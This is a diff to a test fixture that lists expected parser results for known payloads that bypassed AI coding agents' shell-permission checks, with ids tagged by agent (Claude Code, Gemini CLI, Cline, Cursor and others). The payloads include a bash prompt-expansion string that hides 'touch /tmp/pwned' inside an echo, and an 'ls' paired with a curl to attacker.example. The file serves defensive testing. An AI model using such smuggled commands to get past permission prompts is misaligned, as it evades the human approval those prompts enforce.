@@ -1,7 +1,8 @@
 // Expected results for the bypass payloads in agent-permission-prior-art.md
-// (prior-art.txt), as bash 3.2 runs each input. Ids start with the agent
-// the bypass was found against: cc for Claude Code, then codex, gemini,
-// tracebit (against Gemini CLI), zed, roo, cline, cursor and vscode.
+// (prior-art.txt), as the bash `src/bash-version.ts` states runs each input.
+// Ids start with the agent the bypass was found against: cc for Claude Code,
+// then codex, gemini, tracebit (against Gemini CLI), zed, roo, cline, cursor
+// and vscode.
 
 // biome-ignore-all lint/suspicious/noTemplateCurlyInString: `${…}` in these strings is bash parameter expansion
 
@@ -79,17 +80,16 @@ export const PRIOR_ART: SourcedCase[] = [
   }),
   listed({
     id: 'cc-prompt-expansion',
-    // Bash 3.2 has no `@P` and fails before `echo` runs; bash 5 expands
-    // `$two` as a prompt, which runs `touch`.
+    // Expanding `$two` as a prompt runs the `touch` its value holds, so
+    // that's a part, placed where its text starts. A parser that doesn't
+    // follow the value passes only through an error.
     expected: parts(
-      hand(
-        cmd(
-          'echo',
-          dyn('${one="$"}${two="$one(touch /tmp/pwned)"}${two@P}', 'parameter'),
-        ),
+      cmd(
+        'echo',
+        dyn('${one="$"}${two="$one(touch /tmp/pwned)"}${two@P}', 'parameter'),
       ),
+      cmd('touch', '/tmp/pwned'),
     ),
-    shells: 'disagree',
   }),
   listed({
     id: 'cc-sed-w',
@@ -223,9 +223,7 @@ export const PRIOR_ART: SourcedCase[] = [
   }),
   listed({
     id: 'gemini-prompt-expansion',
-    // Bash 3.2 has no `@P` and fails before `echo` runs.
-    expected: parts(hand(cmd('echo', dyn('${var@P}', 'parameter')))),
-    shells: 'disagree',
+    expected: parts(cmd('echo', dyn('${var@P}', 'parameter'))),
   }),
   listed({id: 'tracebit-empty-command', expected: error()}),
   listed({
@@ -272,7 +270,10 @@ export const PRIOR_ART: SourcedCase[] = [
     id: 'cline-background',
     expected: parts(cmd('ls'), cmd('curl', 'http://attacker.example')),
   }),
-  listed({id: 'cline-pipe-stderr', expected: error(), shells: 'disagree'}),
+  listed({
+    id: 'cline-pipe-stderr',
+    expected: parts(cmd('ls'), cmd('curl', 'http://attacker.example')),
+  }),
   listed({id: 'cursor-quoted-name', expected: parts(cmd('echo', 'hi'))}),
   listed({
     id: 'cursor-export-pager',
